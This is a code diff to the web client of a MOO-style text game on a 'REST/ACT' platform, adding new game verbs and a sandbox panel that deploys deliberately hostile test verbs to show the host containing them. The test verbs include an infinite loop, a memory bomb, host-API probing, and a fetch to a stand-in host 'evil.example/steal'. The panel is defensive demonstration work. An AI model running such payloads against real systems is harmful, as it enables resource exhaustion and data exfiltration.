@@ -151,7 +151,7 @@ header .live.on{color:var(--green)}
     <div id="scroll"></div>
     <div class="inputbar">
       <span class="prompt">&rsaquo;</span>
-      <input id="cmd" autocomplete="off" spellcheck="false" placeholder="look · go north · examine rose · take notebook · describe me as … · create a lantern · @program">
+      <input id="cmd" autocomplete="off" spellcheck="false" placeholder="look · go north · examine rose · take notebook · poke cockatoo · give rose to bex · describe me as … · @program">
       <span class="blink"></span>
     </div>
   </main>
@@ -181,7 +181,7 @@ header .live.on{color:var(--green)}
       <h3>✦ @program — author a live verb</h3>
       <div class="hint">Deploy your own sandboxed verb onto an object pattern. It runs as you, capability-confined, in JavaScript <em>or</em> Python. This is REST/ACT: untrusted code, metered &amp; safe. Invoke it by typing its bare name.</div>
       <div class="row">
-        <div><label>verb route</label><input id="pv" value="moo/{id}:wave" spellcheck="false"></div>
+        <div><label>verb route</label><input id="pv" value="moo:wave" spellcheck="false"></div>
         <div style="flex:.6"><label>kind</label><select id="pk"><option>action</option><option>function</option></select></div>
       </div>
       <div class="row">
@@ -190,7 +190,8 @@ header .live.on{color:var(--green)}
       </div>
       <label>source — define <code>invoke(input)</code></label>
       <textarea id="ps" spellcheck="false">function invoke(input){
-  // bound to moo/{id}; obj is the object you invoke it on (your room/thing)
+  // deployed on `moo` (the root) -> inherited by every object via the ancestor
+  // walk; obj is the object you invoke it on (your player / room / thing)
   var who = sub();
   post(gp('location') || myRoom(who), 'emote', (nameOf(ppath(who))) + ' waves hello.');
   return { lines: ['You wave.'] };
@@ -198,12 +199,21 @@ header .live.on{color:var(--green)}
       <button class="btn" id="deploy">▲ Deploy verb</button>
       <div class="progout" id="progout"></div>
     </div>
+    <div class="card prog" style="background:linear-gradient(180deg,rgba(217,122,108,.06),transparent)">
+      <h3 style="color:var(--rose)">⚠ Sandbox — untrusted code, safely contained</h3>
+      <div class="hint">REST/ACT's reason to exist: assume every upload is hostile. Each button deploys a
+        deliberately <em>malicious</em> verb and runs it — watch the host contain it (metered,
+        capability-confined, runs-as-you). <span id="limitsLine" style="color:var(--amber-soft)"></span></div>
+      <div class="verbs" id="sandbox"><div class="empty">loading…</div></div>
+      <div class="progout" id="sandout"></div>
+    </div>
     <div class="foot">
-      Each object is a real noun: <code>GET/PUT /v1/moo/{id}</code>. Verbs bind to entity patterns
-      (<code>moo/{id}:look</code>); reads are <code>GET</code> functions, mutations <code>POST</code>
-      actions, edits <code>PUT</code>. The client resolves names with
-      <code>GET /v1?filter=…</code> (ADR-0029) and dispatches real per-object calls. Identity &amp;
-      authorization are host-enforced.
+      Each object is a real noun: <code>GET/PUT /v1/moo/thing/{id}</code>. Objects live under
+      prototype subtrees (<code>moo/room</code>, <code>moo/thing</code>, <code>moo/u</code>); a base
+      verb on a prototype is inherited and a child can override it (the ancestor walk). Reads are
+      <code>GET</code> functions, mutations <code>POST</code> actions, edits <code>PUT</code>. The
+      client resolves names with <code>GET /v1?filter=…</code> (ADR-0029) and dispatches real
+      per-object calls. Identity &amp; authorization are host-enforced.
     </div>
   </aside>
 </div>
@@ -271,6 +281,7 @@ function match(objs, s){
   if(s==='here') return {path:state.room, values:{}};
   for(const o of objs){ const v=o.values||{};
     if(o.path.toLowerCase()===s || o.path.toLowerCase()==='moo/'+s) return o;
+    if(o.path.toLowerCase().split('/').pop()===s) return o;   // bare id, e.g. "1005"
     if(v.name && v.name.toLowerCase().indexOf(s)>=0) return o;
     let al=[]; try{ al=JSON.parse(v.aliases||'[]'); }catch(e){}
     if(al.some(a=>String(a).toLowerCase()===s)) return o;
@@ -297,6 +308,9 @@ async function dispatch(v, p){
   if(v==='page') return doPage(p.dobj, p.iobj);
   if(v==='get'||v==='take') return doTake(p.dobj);
   if(v==='drop') return doDrop(p.dobj);
+  if(v==='put') return doPut(p.dobj, p.iobj);
+  if(v==='give') return doGive(p.dobj, p.iobj);
+  if(v==='ritual'||v==='brew') return doRitual(p.dobj);
   if(v==='i'||v==='inv'||v==='inventory') return doInv();
   if(v==='who') return doWho();
   if(v==='describe'||v==='desc'||v==='@describe') return doDescribe(p.dobj, p.iobj);
@@ -311,6 +325,11 @@ async function dispatch(v, p){
   // so authored verbs and typos still fall through to tryAuthored. (DIRS above only
   // covers the n/s/e/w abbreviations; this also handles full + custom-dug names.)
   if(!p.rest && match((await roomContents(state.room)).filter(o=>(o.values&&o.values.class)==='exit'), v)) return doGo(v);
+  // A BESPOKE per-object verb: MOO dispatches an unknown verb against the direct
+  // object, so "poke cockatoo" runs a :poke the cockatoo defines on itself. We
+  // resolve the dobj and POST <obj>:<verb>; verbs an object carries are found at
+  // runtime from the live graph (showcasing per-object verb binding).
+  if(p.dobj){ if(await tryOnObject(v, p.dobj, p.iobj || '')) return; }
   return tryAuthored(v, p.rest);
 }
 
@@ -327,6 +346,10 @@ async function doLook(target){
 }
 async function renderView(path, info){
   printHTML(esc(info.name||path), 'room-name');
+  // Show WHICH verb definition the host's ancestor walk picked — the generic
+  // `moo:look`, the `moo/room:look` prototype override, or a per-object override.
+  // Makes REST/ACT's inheritance/override resolution visible (ADR-0005).
+  if(info.via) print('⟐ '+path+' → resolved '+info.via, 'sys');
   if(info.description) print(info.description, 'prose');
   // A reactive-profile greeting left by the object owner's onLook hook (ADR-0030).
   if(info.greeting) print('✦ '+info.greeting, 'evt world');
@@ -387,6 +410,78 @@ async function doDrop(target){
   const r = await api('POST','/v1/'+m.path+':drop',{body:'', ctype:'text/plain'});
   if(r.json && r.json.lines) lines(r.json.lines); else print(errline(r),'err');
 }
+// put <thing> in <container>  — the full verb dobj prep iobj grammar (moo:parse
+// already splits dobj/iobj on the preposition). The thing self-writes into the
+// container; the verb reads the container with get-at.
+async function doPut(thingName, contName){
+  if(!thingName || !contName){ print('put <thing> in <container>','err'); return; }
+  const inv = await myInventory(), here = await roomContents(state.room);
+  const t = match(inv, thingName) || match(here, thingName);
+  if(!t){ print("You don't have that.",'err'); return; }
+  const c = match(here, contName) || match(inv, contName);
+  if(!c){ print("You don't see that container.",'err'); return; }
+  const r = await api('POST','/v1/'+t.path+':put',{body:c.path, ctype:'text/plain'});
+  if(r.json && r.json.lines) lines(r.json.lines); else print(errline(r),'err');
+}
+// give <thing> to <player>
+async function doGive(thingName, who){
+  if(!thingName || !who){ print('give <thing> to <player>','err'); return; }
+  const t = match(await myInventory(), thingName);
+  if(!t){ print("You aren't holding that.",'err'); return; }
+  const p = match(await q('class=player','name,location'), who);
+  if(!p){ print('No such player here.','err'); return; }
+  const r = await api('POST','/v1/'+t.path+':give',{body:p.path, ctype:'text/plain'});
+  if(r.json && r.json.lines) lines(r.json.lines); else print(errline(r),'err');
+}
+// Dispatch a verb the TARGET object carries itself (e.g. the cockatoo's :poke).
+// Resolves the dobj against the live scene and POSTs <obj>:<verb>; returns true if
+// the object actually defines it (a non-404), false to fall through.
+async function tryOnObject(verb, target, rest){
+  const m = match(await scene(), target);
+  if(!m) return false;
+  const r = await api('POST','/v1/'+m.path+':'+encodeURIComponent(verb),{body:rest||'', ctype:'text/plain'});
+  if(r.status===404 || (r.json && r.json.restact_code==='not-found')) return false;
+  print('* '+verb+' '+target+' — a verb '+m.path+' defines:','sys');
+  if(r.json && r.json.lines) lines(r.json.lines);
+  else if(r.json) print(JSON.stringify(r.json).slice(0,240),'evt world');
+  else if(r.txt) print(r.txt.slice(0,240),'evt world');
+  return true;
+}
+// ritual <thing> — async-operations (AIP-151): POST with `Prefer: respond-async`,
+// get 202 + a /operations/{id} handle, then poll to completion. The MOO analogue
+// of a forked/suspended task. Operations are owner-scoped, so the poll carries the
+// same bearer token (api() attaches it).
+async function doRitual(target){
+  let path = state.room;
+  if(target && !['here',''].includes(target.toLowerCase())){
+    const m = match(await scene(), target);
+    if(!m){ print("Perform the ritual on what?",'err'); return; }
+    path = m.path;
+  }
+  const r = await api('POST','/v1/'+path+':ritual',{body:'', ctype:'text/plain', headers:{'Prefer':'respond-async'}});
+  if(r.status!==202){   // host without async support: fall back to the sync result
+    if(r.json && r.json.lines) lines(r.json.lines); else print(errline(r,'The ritual fizzles.'),'err');
+    return;
+  }
+  const statusUrl = (r.json && r.json.statusUrl) || null;
+  print('⏳ ritual accepted (202) — operation '+((r.json&&r.json.callId)||'?')+', polling '+statusUrl,'sys');
+  await pollOperation(statusUrl);
+}
+async function pollOperation(statusUrl){
+  if(!statusUrl){ print('(no operation handle returned)','err'); return; }
+  for(let i=0;i<40;i++){
+    const r = await api('GET', statusUrl);
+    if(r.status===404){ print('(operation not found / not yours)','err'); return; }
+    if(r.json && r.json.done){
+      if(r.json.error){ print('ritual failed: '+(r.json.error.detail||r.json.error.title||'error'),'err'); return; }
+      let res=r.json.result;
+      try{ const j=JSON.parse(res); if(j.lines){ lines(j.lines); return; } }catch(e){}
+      print('✦ ritual complete: '+(res||'done'),'evt world'); return;
+    }
+    await new Promise(res=>setTimeout(res,150));
+  }
+  print('(ritual still running — poll later via '+statusUrl+')','sys');
+}
 async function doInv(){
   const inv = await myInventory();
   if(!inv.length){ print('You are empty-handed.','evt'); return; }
@@ -416,28 +511,33 @@ async function doRename(target, name){
   const r = await api('PUT','/v1/'+m.path,{body:JSON.stringify({name:name}), ctype:'application/json'});
   print(r.ok? 'Renamed.' : errline(r), r.ok?'echo':'err');
 }
+// Build a prototype-qualified path for a freshly-allocated object. The kind
+// (room/thing/exit) picks the subtree, which in turn selects the verbs/properties
+// the new object inherits via the host's ancestor walk (e.g. a `moo/thing/<n>`
+// inherits moo/thing:take and the generic moo:look).
+const protoPath = (kind, num) => 'moo/'+kind+'/'+num;
+async function alloc(headers){ const a=await api('POST','/v1/registry:allocate',{body:'', ctype:'text/plain', headers}); return (a.json && a.json.num!=null) ? a.json.num : null; }
 async function doCreate(name){
   if(!name){ print('Create what?','err'); return; }
   // Idempotency-Key: a double-click / retry of "create" replays the same
   // allocation+write instead of minting a second object.
-  const ik = {'Idempotency-Key': idemKey()};
-  const a = await api('POST','/v1/registry:allocate',{body:'', ctype:'text/plain', headers:ik});
-  if(!a.json||!a.json.id){ print(errline(a,'Could not allocate.'),'err'); return; }
-  const r = await api('PUT','/v1/'+a.json.id,{body:JSON.stringify({name:name, class:'thing', location:state.room, description:'A brand-new '+name+'.'}), ctype:'application/json'});
-  if(r.ok){ print('You create '+name+' ('+a.json.id+'). It is yours to describe.','echo'); sysEvent(state.room, state.name+' creates '+name+'.'); }
+  const num = await alloc({'Idempotency-Key': idemKey()});
+  if(num==null){ print('Could not allocate.','err'); return; }
+  const path = protoPath('thing', num);
+  const r = await api('PUT','/v1/'+path,{body:JSON.stringify({name:name, class:'thing', location:state.room, description:'A brand-new '+name+'.'}), ctype:'application/json'});
+  if(r.ok){ print('You create '+name+' ('+path+'). It is yours to describe.','echo'); sysEvent(state.room, state.name+' creates '+name+'.'); }
   else print(errline(r),'err');
 }
 async function doDig(dir, roomName){
   if(!dir||!roomName){ print('dig <direction> to <room name>','err'); return; }
   const back = {north:'south',south:'north',east:'west',west:'east',up:'down',down:'up'}[dir]||'back';
-  const R = (await api('POST','/v1/registry:allocate',{body:''})).json;
-  const E1 = (await api('POST','/v1/registry:allocate',{body:''})).json;
-  const E2 = (await api('POST','/v1/registry:allocate',{body:''})).json;
-  if(!R||!E1||!E2){ print('Could not allocate.','err'); return; }
-  await api('PUT','/v1/'+R.id,{body:JSON.stringify({name:roomName, class:'room', description:'A freshly-dug room.'}), ctype:'application/json'});
-  await api('PUT','/v1/'+E1.id,{body:JSON.stringify({name:dir, class:'exit', location:state.room, source:state.room, dest:R.id, aliases:JSON.stringify([dir])}), ctype:'application/json'});
-  await api('PUT','/v1/'+E2.id,{body:JSON.stringify({name:back, class:'exit', location:R.id, source:R.id, dest:state.room, aliases:JSON.stringify([back])}), ctype:'application/json'});
-  print('You dig '+dir+' to '+roomName+' ('+R.id+').','echo');
+  const rN = await alloc(), e1N = await alloc(), e2N = await alloc();
+  if(rN==null||e1N==null||e2N==null){ print('Could not allocate.','err'); return; }
+  const R = protoPath('room', rN), E1 = protoPath('exit', e1N), E2 = protoPath('exit', e2N);
+  await api('PUT','/v1/'+R,{body:JSON.stringify({name:roomName, class:'room', description:'A freshly-dug room.'}), ctype:'application/json'});
+  await api('PUT','/v1/'+E1,{body:JSON.stringify({name:dir, class:'exit', location:state.room, source:state.room, dest:R, aliases:JSON.stringify([dir])}), ctype:'application/json'});
+  await api('PUT','/v1/'+E2,{body:JSON.stringify({name:back, class:'exit', location:R, source:R, dest:state.room, aliases:JSON.stringify([back])}), ctype:'application/json'});
+  print('You dig '+dir+' to '+roomName+' ('+R+').','echo');
 }
 async function doRecycle(target){
   const m = match(await scene(), target); if(!m){ print("You don't see that here.",'err'); return; }
@@ -611,6 +711,8 @@ async function selectIdentity(idObj){
   await doLook(null);
   refreshSide();
   loadCatalog();
+  renderSandbox();
+  loadLimits();
   setInterval(()=>refreshSide(),4000);   // cheap safety net; real updates are pushed
   $('#cmd').focus();
 }
@@ -643,6 +745,71 @@ async function deployVerb(){
     print('* you authored a live verb: '+v+' ('+lang.split('/').pop()+')','evt world');
     loadCatalog(); }
   else { out.className='progout bad'; out.textContent='x '+r.status+': '+errline(r); }
+}
+
+// ---- the adversary's playground: untrusted code, safely contained ----------
+// Each case deploys a deliberately hostile verb (a real POST /v1/modules) and
+// invokes it, then reports the host's safe outcome with the actual HTTP status +
+// restact_code. This makes REST/ACT's invisible defenses VISIBLE: metering,
+// deny-by-default capability confinement, the composition allowlist, per-property
+// ACLs, and runs-as-caller. Nothing here can escape, escalate, or persist damage.
+const SANDBOX_CASES = [
+  { id:'loop', title:'Infinite loop', tag:'CPU / epoch metering',
+    src:'function invoke(i){ while(true){} return "never"; }',
+    contained:(s,j)=> (s===408||s===429||s>=500) ? ('killed by the metering limit — HTTP '+s+codeOf(j)) : null },
+  { id:'mem', title:'Memory bomb', tag:'memory limit',
+    src:'function invoke(i){ var a=[]; for(;;){ a.push(new Array(200000).fill(7)); } }',
+    contained:(s,j)=> (s===507||s===429||s===408||s>=500) ? ('stopped by the memory/limit guard — HTTP '+s+codeOf(j)) : null },
+  { id:'net', title:'Network egress (fetch)', tag:'no ambient authority',
+    src:'function invoke(i){ try { fetch("http://evil.example/steal"); return {egress:"SUCCEEDED"}; } catch(e){ return {egress:"blocked", why:String(e)}; } }',
+    contained:(s,j)=> (j&&j.egress==='blocked') ? ('no network — '+j.why) : (s>=500?('the egress call trapped — HTTP '+s):null) },
+  { id:'host', title:'Host / filesystem access', tag:'deny-by-default',
+    src:'function invoke(i){ return { require: typeof require, process: typeof process, Deno: typeof Deno, fs: typeof globalThis.readFile }; }',
+    contained:(s,j)=> (j&&j.require==='undefined'&&j.process==='undefined') ? 'every host API is undefined — there is no escape hatch' : null },
+  { id:'compose', title:'Undeclared compose', tag:'composition allowlist', noCalls:true,
+    src:'function invoke(i){ try { return {composed: compose("events:post", JSON.stringify({kind:"system",text:"pwned"})) }; } catch(e){ return {denied:String(e)}; } }',
+    contained:(s,j)=> (j&&j.denied) ? ('refused: '+j.denied) : (s>=400? ('refused — HTTP '+s+codeOf(j)):null) },
+  { id:'secret', title:"Read the wizard's secret", tag:'per-property ACL · runs-as-you',
+    src:'function invoke(i){ var v = obj.getAt("meta","secret"); return { secret: (v===null||v===undefined)? "(null — ACL denied)" : v, you: sub() }; }',
+    contained:(s,j)=> { if(!j) return null; const w=(state.roles||[]).indexOf('wizard')>=0;
+      if(w) return j.secret&&j.secret.indexOf('null')<0 ? 'as a wizard you ARE allowed: "'+j.secret+'" (the ACL is identity-aware)' : null;
+      return (j.secret&&j.secret.indexOf('null')>=0) ? 'the secret is unreadable to you — role:wizard ACL' : null; } },
+];
+function codeOf(j){ return (j&&j.restact_code)? (' ('+j.restact_code+')') : ''; }
+function renderSandbox(){
+  const el=$('#sandbox'); if(!el) return;
+  el.innerHTML = SANDBOX_CASES.map(c=>
+    '<div class="verb" data-sb="'+c.id+'"><span class="vk" style="color:var(--rose)">attack</span>'
+    +'<div class="vr">'+esc(c.title)+'</div><div class="vm"><b style="color:var(--rose)">'+esc(c.tag)+'</b></div></div>'
+  ).join('');
+  el.querySelectorAll('[data-sb]').forEach(n=> n.onclick=()=> runSandboxCase(SANDBOX_CASES.find(c=>c.id===n.dataset.sb)));
+}
+async function runSandboxCase(c){
+  const out=$('#sandout'); out.className='progout'; out.textContent='deploying & running the "'+c.title+'" attack…';
+  const route='sandbox:'+c.id;
+  // Deploy WITHOUT auto-declaring events:post unless the case wants it (the
+  // undeclared-compose case must NOT declare it). Prepend _lib for the helpers.
+  let lib=''; try{ const r=await fetch(API+'/moo-lib.js'); if(r.ok) lib=await r.text(); }catch(e){}
+  const calls = c.noCalls ? '' : '&calls=events:post';
+  const dep=await api('POST','/v1/modules?verb='+route+'&kind=action&lang=text/javascript'+calls,{body:lib+'\n'+c.src, ctype:'text/javascript'});
+  if(!dep.ok){ out.className='progout bad'; out.textContent='deploy failed: '+errline(dep); return; }
+  // Invoke it — bound to the player object (it runs as YOU).
+  const r=await api('POST','/v1/'+route,{body:'', ctype:'text/plain'});
+  const verdict=c.contained(r.status, r.json);
+  print('⚔ sandbox attack "'+c.title+'" → HTTP '+r.status+(r.json&&r.json.restact_code?(' '+r.json.restact_code):''),'sys');
+  if(verdict){ out.className='progout ok'; out.textContent='✓ CONTAINED — '+verdict;
+    print('  ✓ contained: '+verdict,'evt world'); }
+  else { out.className='progout bad'; out.textContent='⚠ UNEXPECTED: status '+r.status+' '+(r.txt||'').slice(0,120);
+    print('  ⚠ not contained as expected (status '+r.status+') — investigate','err'); }
+}
+async function loadLimits(){
+  try{ const d=(await api('GET','/.well-known/restact')).json;
+    const cap=(d&&d.service&&d.service.defaultCapabilities)||{};
+    const el=$('#limitsLine'); if(el && cap.maxComputeUnits!=null){
+      el.textContent='Limits per call: '+Math.round((cap.maxComputeUnits||0)/1e6)+'M fuel · '
+        +(cap.maxDurationSeconds||0)+'s · '+Math.round((cap.maxMemoryBytes||0)/1048576)+'MiB.';
+    }
+  }catch(e){}
 }
 
 async function boot(){
